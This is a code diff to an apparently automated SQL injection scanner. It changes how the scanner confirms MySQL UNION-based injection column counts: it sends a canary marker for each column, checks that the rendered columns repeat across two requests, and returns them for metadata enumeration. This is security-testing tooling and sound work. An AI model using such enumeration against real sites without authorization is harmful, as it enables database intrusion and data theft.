@@ -1271,21 +1271,29 @@ def _decode_mysql_hex_list(raw: str, limit: int) -> tuple[str, ...]:
 def _verify_mysql_union_columns(
     url: str, parameter: str, selected: str, context: SqlParameterContext, union_columns: int,
     request: Callable[[str], ScannerObservation], report: Callable[[str, int, ScannerObservation], None],
-) -> None:
-    """Reconfirm a persisted UNION width with two independent marker responses."""
+) -> tuple[int, ...]:
+    """Reconfirm UNION width and rediscover rendered columns with repeatable canaries."""
     if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
         raise ValueError("UNION column count is outside the supported bound.")
-    marker = _MARKER
-    payload = _mysql_metadata_union_value(selected, context, f"'{marker}'", union_columns)
+    markers = (_MARKER, *(f"SWARM_UCOL_{index:02d}_7F3A91" for index in range(2, union_columns + 1)))
+    payload = _mysql_metadata_union_value(
+        selected, context, tuple(f"'{marker}'" for marker in markers), union_columns
+    )
+    visible_sets = []
     observations = []
     for repetition in (1, 2):
         observation = request(_make_url(url, parameter, payload))
         report(payload, repetition, observation)
         observations.append(observation)
-    if not all(_union_marker_is_query_result(item, payload) for item in observations):
+        visible_sets.append(tuple(
+            index for index, marker in enumerate(markers)
+            if _union_marker_is_query_result(observation, payload, marker)
+        ))
+    if not visible_sets[0] or visible_sets[0] != visible_sets[1]:
         raise ValueError("Persisted UNION result shape did not pass repeatable worker-side verification.")
     if observations[0].status_code != observations[1].status_code:
         raise ValueError("UNION result shape responses were not consistent.")
+    return visible_sets[0]
 
 
 def enumerate_mysql_metadata(
@@ -1346,7 +1354,7 @@ def enumerate_mysql_metadata(
         raise ValueError("No repeatable UNION query result was verified; metadata enumeration is inconclusive.")
 
     else:
-        _verify_mysql_union_columns(
+        visible_columns = _verify_mysql_union_columns(
             url, parameter, selected, context, union_columns,
             request, report,
         )
